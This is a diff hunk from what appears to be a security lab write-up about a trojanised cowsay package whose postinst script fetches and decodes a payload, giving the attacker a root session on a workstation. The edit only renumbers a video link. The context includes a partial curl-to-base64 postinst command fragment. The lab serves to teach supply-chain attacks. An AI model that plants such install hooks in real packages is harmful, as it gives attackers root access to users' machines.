@@ -109,7 +109,7 @@ Each piece of the `postinst` line does one job: `curl --silent … | base64 -d >
  
 The install output was completely normal (`Unpacking → Setting up cowsay → Processing triggers`) with no trace of the payload, and the handler caught a new session — this time **`root @ ws-21`**, because `postinst` ran as root. Same payload as Lesson 2, far higher privileges — that's why attackers hide in packages.
  
-[Task 4 Video](https://drive.google.com/file/d/1_lrTNOBBa98Kh1-2RcKWfC_Ip3PZddG4/view?usp=sharing)
+[Task 3 Video](https://drive.google.com/file/d/1_lrTNOBBa98Kh1-2RcKWfC_Ip3PZddG4/view?usp=sharing)
 
 <img width="723" height="451" alt="04b_lesson3_sessions_root_callback" src="https://github.com/user-attachments/assets/f1db4623-3c39-4f6f-9d5f-55a9847e290e" />
  
